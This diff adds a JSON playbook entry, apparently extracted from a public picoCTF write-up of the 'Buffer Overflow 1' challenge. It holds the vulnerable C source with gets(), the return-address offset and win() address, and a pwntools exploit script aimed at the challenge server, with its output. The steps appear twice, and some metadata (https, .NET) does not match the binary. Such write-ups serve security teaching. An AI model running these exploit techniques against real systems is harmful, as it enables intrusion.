@@ -1,0 +1,373 @@
+{
+  "id": "razeini-ctf-writeups-4e84965561f7",
+  "technique_id": "TECH-ABB1B2751929A18D",
+  "name": "Buffer Overflow 1",
+  "category": "pwn",
+  "schema_category": "binary_exploitation",
+  "subcategory": "buffer_overflow",
+  "platform": "picoCTF informational",
+  "difficulty": "medium",
+  "os": "",
+  "services": [
+    "https"
+  ],
+  "technologies": [
+    "Python",
+    ".NET"
+  ],
+  "description": "The challenge presents a 32-bit ELF binary vulnerable to a stack-based buffer overflow. Unlike challenges requiring local variable modification, the goal here is to hijack execution flow by overwriting the saved return address on the stack to jump directly to an uncalled win() function.",
+  "concept": "Inspecting the provided source code (vuln.c) reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100). Executing the binary with this input caused a crash at EIP = 0x62616161. Inspecting the offset via pattern offset 0x62616161 (or cyclic_find in pwntools) confirmed the exact return address offset at 44 bytes. Target Address: Disassembling the binary with GDB (print win) yields the static address of win(): 0x080491f6.",
+  "objective": "Reproduce the documented solution for Buffer Overflow 1 and recover the flag.",
+  "prerequisites": [
+    "Since modern Linux distribution environments (such as Ubuntu 24.04 / WSL2) are 64-bit by default, attempting to run or test 32-bit ELF binaries locally can result in FileNotFoundError or execution failures due to missing dynamic linkers and C standard libraries. To enable cross-architecture support for local debugging: Install: sudo apt install -y libc6:i386 libstdc++6:i386"
+  ],
+  "indicators": [
+    "Mitigations & Binary Protections",
+    "Environment Setup (32-bit Support on 64-bit Systems)",
+    "Vulnerability Analysis",
+    "Stack Layout"
+  ],
+  "flag_method": {
+    "method": "Not explicitly documented in the source.",
+    "format": "PREFIX{...}"
+  },
+  "lessons_learned": [
+    "Control Flow Hijacking: Overwriting the saved instruction pointer (EIP) allows redirecting execution flow to arbitrary target functions or shellcode.",
+    "Cross-Architecture Support: Executing 32-bit ELF binaries on 64-bit Linux hosts requires system-level multiarch libraries (libc6:i386).",
+    "Data Packing & Endianness: Memory addresses must be packed in 32-bit Little-Endian format (p32()) to match x86 architecture constraints.",
+    "Local Validation Workflow: Utilizing mock files (flag.txt) and process execution flags (LOCAL) ensures local payload stability prior to remote network deployment.",
+    "Protections Analysis: Checking binaries via checksec determines whether exploit vectors can rely on fixed memory offsets (No PIE / No Canary).",
+    "Exploit Stability & Stack Alignment: Redirecting control flow to execution primitives like win() without repairing the stack pointer ($ESP) or handling the exit frame will retrieve the flag successfully but result in a process crash."
+  ],
+  "negative_results": [],
+  "source": {
+    "repository": "RazEini/ctf-writeups",
+    "url": "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/buffer%20overflow%201/README.md",
+    "author": "RazEini",
+    "license": "MIT",
+    "path": "picoCTF/Binary_Exploitation/buffer overflow 1/README.md",
+    "commit": "3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40",
+    "retrieved_at": "2026-11-25T16:42:05.704653+00:00",
+    "content_sha256": "0ea1d195b8d425ea4873f4233f97ab4b0d91e443f026626cd6b4038869135fce",
+    "usage_note": "Derived methodology; source repository license: MIT.",
+    "playbook_sha256": "b3f5dac6195d532f1d541ff299e8fef558c4a76d85e7d64420864aa7adbe2443",
+    "static_validation": {
+      "method": "static_parse_only",
+      "note": "Snippets were parsed by a local interpreter but not executed.",
+      "checked": 6,
+      "passed": 5,
+      "failed": 1,
+      "skipped": 1,
+      "failures": [
+        {
+          "step": 7,
+          "kind": "bash",
+          "error": "bash: line 4: `[+] Receiving all data: Done (90B)'"
+        }
+      ]
+    },
+    "extractor_version": "3",
+    "source_urls": [
+      "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/buffer%20overflow%201/README.md"
+    ]
+  },
+  "source_urls": [
+    "https://github.com/RazEini/ctf-writeups/blob/3e5ab2932b4f6d8cd37897816fa662f4bfaa7b40/picoCTF/Binary_Exploitation/buffer%20overflow%201/README.md"
+  ],
+  "source_repository": "RazEini/ctf-writeups",
+  "author": "RazEini",
+  "license": "MIT",
+  "verification": {
+    "status": "imported",
+    "tested": false,
+    "notes": "Extracted from a public write-up; not independently executed. Static parse check: 5/6 snippets parsed; none executed.",
+    "evidence": "",
+    "updated_at": "2026-11-25T16:42:05.704711+00:00"
+  },
+  "validation_status": "unverified",
+  "validation_notes": "Extracted from a public write-up; not independently reproduced or executed in a challenge environment.",
+  "when": {
+    "signals": [
+      "Buffer Overflow 1",
+      "buffer_overflow",
+      "picoCTF informational"
+    ],
+    "services": [
+      "https"
+    ],
+    "os": ""
+  },
+  "steps": [
+    {
+      "id": "mitigations-binary-protections",
+      "phase": "analysis",
+      "title": "Mitigations & Binary Protections",
+      "action": "The absence of Stack Canaries and PIE (Position Independent Executable) allows crafting a deterministic exploit payload using static memory addresses.",
+      "purpose": "",
+      "precondition": "Since modern Linux distribution environments (such as Ubuntu 24.04 / WSL2) are 64-bit by default, attempting to run or test 32-bit ELF binaries locally can result in FileNotFoundError or execution failures due to missing dynamic linkers and C standard libraries. To enable cross-architecture support for local debugging: Install: sudo apt install -y libc6:i386 libstdc++6:i386",
+      "command": "gdb ./vuln\ngef> checksec\n[+] checksec for './vuln'\nCanary                        : ✘  # Stack Canary disabled -> Allows return address overwriting\nNX                            : ✘  # Non-Executable stack disabled -> Code execution on stack is possible\nPIE                           : ✘  # Position Independent Executable disabled -> Static win() address (0x080491f6)\nFortify                       : ✘  # Compile-time buffer checks disabled\nRelRO                         : Partial # Global Offset Table (GOT) is partially protected",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Environment Setup (32-bit Support on 64-bit Systems)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "environment-setup-32-bit-support-on-64-bit-systems",
+      "phase": "analysis",
+      "title": "Environment Setup (32-bit Support on 64-bit Systems)",
+      "action": "Since modern Linux distribution environments (such as Ubuntu 24.04 / WSL2) are 64-bit by default, attempting to run or test 32-bit ELF binaries locally can result in FileNotFoundError or execution failures due to missing dynamic linkers and C standard libraries. To enable cross-architecture support for local debugging:",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Enable i386 architecture support and install required 32-bit runtime C libraries\nsudo dpkg --add-architecture i386\nsudo apt update\nsudo apt install -y libc6:i386 libstdc++6:i386",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnerability Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vulnerability-analysis",
+      "phase": "analysis",
+      "title": "Vulnerability Analysis",
+      "action": "Inspecting the provided source code (vuln.c) reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100). Executing the binary with this input caused a crash at EIP = 0x62616161. Inspecting the offset via pattern offset 0x62616161 (or cyclic_find in pwntools) confirmed the exact return address offset at 44 bytes. Target Address: Disassembling the binary with GDB (print win) yields the static ad",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "void win() {\n    char buf[FLAGSIZE];\n    FILE *f = fopen(\"flag.txt\", \"r\");\n    if (f == NULL) {\n        printf(\"Please create 'flag.txt' in this directory with your own debugging flag.\\n\");\n        exit(0);\n    }\n    fgets(buf, FLAGSIZE, f);\n    printf(buf);\n}\n\nvoid vuln() {\n    char buf[BUFSIZE];\n    gets(buf);\n    printf(\"Okay, time to return... Fingers Crossed... Jumping to 0x%x\\n\", get_return_address());\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100).",
+      "next_step": "Stack Layout",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "stack-layout",
+      "phase": "analysis",
+      "title": "Stack Layout",
+      "action": "To hijack execution flow: 1. Send 44 bytes of dummy padding ('A' x 44) to fill the stack buffer up to the return address. 2. Append the address of win() (0x080491f6) encoded as a 32-bit integer in little-endian byte order (\\xf6\\x91\\x04\\x08). 3. Send the payload to replace the function's saved return address, causing vuln() to return directly into win().",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[ High Memory ]\n+-----------------------+\n|  win() Address        | <-- Overwrites Saved EIP (4 bytes: 0x080491f6)\n+-----------------------+\n|  Saved EBP            | <-- Overwritten (4 bytes)\n+-----------------------+\n|  Padding ('A' * 40)   | <-- Fills buf[BUFSIZE]\n+-----------------------+\n[ Low Memory  ]",
+      "next_step": "Exploit Script (`solve.py`)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`)",
+      "action": "Usage:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n# Allows running locally ($python3 solve.py LOCAL) or remotely ($ python3 solve.py)\nif args.LOCAL:\n    r = process('./vuln')\nelse:\n    # Update host and port according to the active instance\n    r = remote('saturn.picoctf.net', 60649)\n\n# Address of win() function extracted via GDB\nwin_addr = 0x080491f6\n\n# Construct payload: 44 bytes padding + win() address in 32-bit little-endian\npayload = b'A' * 44 + p32(win_addr)\n\n# Send payload when prompted\nr.recvuntil(b'Please enter your string: ')\nr.sendline(payload)\n\n# Receive and display output\nprint(r.recvall().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Local Testing (Dry Run)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py-command-2",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`) (command 2)",
+      "action": "Usage:",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Run against remote server\npython3 solve.py\n\n# Run locally\npython3 solve.py LOCAL",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Local Testing (Dry Run)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "local-testing-dry-run",
+      "phase": "analysis",
+      "title": "Local Testing (Dry Run)",
+      "action": "Before attacking the remote server, local verification ensures the payload logic correctly redirects execution flow. Creating a dummy flag file simulates remote file access: Note on SIGSEGV (Crash): The local run terminates with SIGSEGV (pid 1515) after printing the flag. This is expected behavior: win() is called via return address hijacking without a valid saved stack frame/return address to transition back to, causing the process to crash upon returning from win().",
+      "purpose": "",
+      "precondition": "",
+      "command": "echo \"<REDACTED_FLAG>\" > flag.txt\npython3 solve.py LOCAL\n[+] Starting local process './vuln': pid 1515\n[+] Receiving all data: Done (90B)\n[*] Process './vuln' stopped with exit code -11 (SIGSEGV) (pid 1515)\n\nOkay, time to return... Fingers Crossed... Jumping to 0x80491f6\n<REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "return address hijacking without a valid saved stack frame/return address to transition back to, causing the process to crash upon returning from win().",
+      "next_step": "Remote Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "remote-exploitation",
+      "phase": "exploitation",
+      "title": "Remote Exploitation",
+      "action": "Executing the exploit script against the remote picoCTF instance retrieves the real flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py\n[+] Opening connection to saturn.picoctf.net on port : Done\n[+] Receiving all data: Done\n[*] Closed connection to saturn.picoctf.net port \n\nOkay, time to return... Fingers Crossed... Jumping to 0x80491f6\n<REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "phases": [
+    {
+      "id": "mitigations-binary-protections",
+      "phase": "analysis",
+      "title": "Mitigations & Binary Protections",
+      "action": "The absence of Stack Canaries and PIE (Position Independent Executable) allows crafting a deterministic exploit payload using static memory addresses.",
+      "purpose": "",
+      "precondition": "Since modern Linux distribution environments (such as Ubuntu 24.04 / WSL2) are 64-bit by default, attempting to run or test 32-bit ELF binaries locally can result in FileNotFoundError or execution failures due to missing dynamic linkers and C standard libraries. To enable cross-architecture support for local debugging: Install: sudo apt install -y libc6:i386 libstdc++6:i386",
+      "command": "gdb ./vuln\ngef> checksec\n[+] checksec for './vuln'\nCanary                        : ✘  # Stack Canary disabled -> Allows return address overwriting\nNX                            : ✘  # Non-Executable stack disabled -> Code execution on stack is possible\nPIE                           : ✘  # Position Independent Executable disabled -> Static win() address (0x080491f6)\nFortify                       : ✘  # Compile-time buffer checks disabled\nRelRO                         : Partial # Global Offset Table (GOT) is partially protected",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Environment Setup (32-bit Support on 64-bit Systems)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "environment-setup-32-bit-support-on-64-bit-systems",
+      "phase": "analysis",
+      "title": "Environment Setup (32-bit Support on 64-bit Systems)",
+      "action": "Since modern Linux distribution environments (such as Ubuntu 24.04 / WSL2) are 64-bit by default, attempting to run or test 32-bit ELF binaries locally can result in FileNotFoundError or execution failures due to missing dynamic linkers and C standard libraries. To enable cross-architecture support for local debugging:",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Enable i386 architecture support and install required 32-bit runtime C libraries\nsudo dpkg --add-architecture i386\nsudo apt update\nsudo apt install -y libc6:i386 libstdc++6:i386",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Vulnerability Analysis",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "vulnerability-analysis",
+      "phase": "analysis",
+      "title": "Vulnerability Analysis",
+      "action": "Inspecting the provided source code (vuln.c) reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100). Executing the binary with this input caused a crash at EIP = 0x62616161. Inspecting the offset via pattern offset 0x62616161 (or cyclic_find in pwntools) confirmed the exact return address offset at 44 bytes. Target Address: Disassembling the binary with GDB (print win) yields the static ad",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "void win() {\n    char buf[FLAGSIZE];\n    FILE *f = fopen(\"flag.txt\", \"r\");\n    if (f == NULL) {\n        printf(\"Please create 'flag.txt' in this directory with your own debugging flag.\\n\");\n        exit(0);\n    }\n    fgets(buf, FLAGSIZE, f);\n    printf(buf);\n}\n\nvoid vuln() {\n    char buf[BUFSIZE];\n    gets(buf);\n    printf(\"Okay, time to return... Fingers Crossed... Jumping to 0x%x\\n\", get_return_address());\n}",
+      "language": "c",
+      "tool": "",
+      "expected": "reveals the use of the unsafe gets() function inside vuln(): Offset Identification: Generated a unique 100-byte De Bruijn sequence in GDB/GEF (pattern create 100).",
+      "next_step": "Stack Layout",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "stack-layout",
+      "phase": "analysis",
+      "title": "Stack Layout",
+      "action": "To hijack execution flow: 1. Send 44 bytes of dummy padding ('A' x 44) to fill the stack buffer up to the return address. 2. Append the address of win() (0x080491f6) encoded as a 32-bit integer in little-endian byte order (\\xf6\\x91\\x04\\x08). 3. Send the payload to replace the function's saved return address, causing vuln() to return directly into win().",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "",
+      "language": "text",
+      "tool": "",
+      "expected": "[ High Memory ]\n+-----------------------+\n|  win() Address        | <-- Overwrites Saved EIP (4 bytes: 0x080491f6)\n+-----------------------+\n|  Saved EBP            | <-- Overwritten (4 bytes)\n+-----------------------+\n|  Padding ('A' * 40)   | <-- Fills buf[BUFSIZE]\n+-----------------------+\n[ Low Memory  ]",
+      "next_step": "Exploit Script (`solve.py`)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`)",
+      "action": "Usage:",
+      "purpose": "",
+      "precondition": "",
+      "command": "",
+      "code": "from pwn import *\n\n# Allows running locally ($python3 solve.py LOCAL) or remotely ($ python3 solve.py)\nif args.LOCAL:\n    r = process('./vuln')\nelse:\n    # Update host and port according to the active instance\n    r = remote('saturn.picoctf.net', 60649)\n\n# Address of win() function extracted via GDB\nwin_addr = 0x080491f6\n\n# Construct payload: 44 bytes padding + win() address in 32-bit little-endian\npayload = b'A' * 44 + p32(win_addr)\n\n# Send payload when prompted\nr.recvuntil(b'Please enter your string: ')\nr.sendline(payload)\n\n# Receive and display output\nprint(r.recvall().decode())",
+      "language": "python",
+      "tool": "",
+      "expected": "",
+      "next_step": "Local Testing (Dry Run)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "exploit-script-solve-py-command-2",
+      "phase": "exploitation",
+      "title": "Exploit Script (`solve.py`) (command 2)",
+      "action": "Usage:",
+      "purpose": "",
+      "precondition": "",
+      "command": "# Run against remote server\npython3 solve.py\n\n# Run locally\npython3 solve.py LOCAL",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "Local Testing (Dry Run)",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "local-testing-dry-run",
+      "phase": "analysis",
+      "title": "Local Testing (Dry Run)",
+      "action": "Before attacking the remote server, local verification ensures the payload logic correctly redirects execution flow. Creating a dummy flag file simulates remote file access: Note on SIGSEGV (Crash): The local run terminates with SIGSEGV (pid 1515) after printing the flag. This is expected behavior: win() is called via return address hijacking without a valid saved stack frame/return address to transition back to, causing the process to crash upon returning from win().",
+      "purpose": "",
+      "precondition": "",
+      "command": "echo \"<REDACTED_FLAG>\" > flag.txt\npython3 solve.py LOCAL\n[+] Starting local process './vuln': pid 1515\n[+] Receiving all data: Done (90B)\n[*] Process './vuln' stopped with exit code -11 (SIGSEGV) (pid 1515)\n\nOkay, time to return... Fingers Crossed... Jumping to 0x80491f6\n<REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "return address hijacking without a valid saved stack frame/return address to transition back to, causing the process to crash upon returning from win().",
+      "next_step": "Remote Exploitation",
+      "fallback": "",
+      "risk": "low"
+    },
+    {
+      "id": "remote-exploitation",
+      "phase": "exploitation",
+      "title": "Remote Exploitation",
+      "action": "Executing the exploit script against the remote picoCTF instance retrieves the real flag:",
+      "purpose": "",
+      "precondition": "",
+      "command": "python3 solve.py\n[+] Opening connection to saturn.picoctf.net on port : Done\n[+] Receiving all data: Done\n[*] Closed connection to saturn.picoctf.net port \n\nOkay, time to return... Fingers Crossed... Jumping to 0x80491f6\n<REDACTED_FLAG>",
+      "code": "",
+      "language": "bash",
+      "tool": "",
+      "expected": "",
+      "next_step": "",
+      "fallback": "",
+      "risk": "low"
+    }
+  ],
+  "tools": [
+    "python",
+    "pwntools",
+    "gdb",
+    "checksec",
+    "file"
+  ],
+  "playbook_type": "challenge",
+  "success_count": 0,
+  "failure_count": 0,
+  "pending_review": [],
+  "created_at": "2026-11-25T16:42:05.902067+00:00",
+  "updated_at": "2026-11-26T14:18:29.460783+00:00"
+}
